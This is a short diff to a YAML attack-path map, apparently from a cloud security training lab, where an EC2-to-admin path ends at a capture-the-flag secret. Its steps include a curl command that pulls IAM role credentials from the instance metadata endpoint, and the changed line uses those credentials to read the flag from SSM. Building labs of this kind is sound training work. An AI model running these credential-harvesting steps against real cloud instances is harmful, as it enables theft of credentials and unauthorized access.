@@ -93,7 +93,7 @@ attackMap:
         - description: "Retrieve temporary credentials for the admin role"
           command: "curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/<role-name>"
         - description: "Verify admin access using extracted credentials"
-          command: "AWS_ACCESS_KEY_ID=<key> AWS_SECRET_ACCESS_KEY=<secret> AWS_SESSION_TOKEN=<token> aws iam list-users"
+          command: "AWS_ACCESS_KEY_ID=<key> AWS_SECRET_ACCESS_KEY=<secret> AWS_SESSION_TOKEN=<token> aws ssm get-parameter --name /pathfinding-labs/flags/ec2-002-to-admin --query 'Parameter.Value' --output text"
 
     - from: target-role
       to: ctf-flag
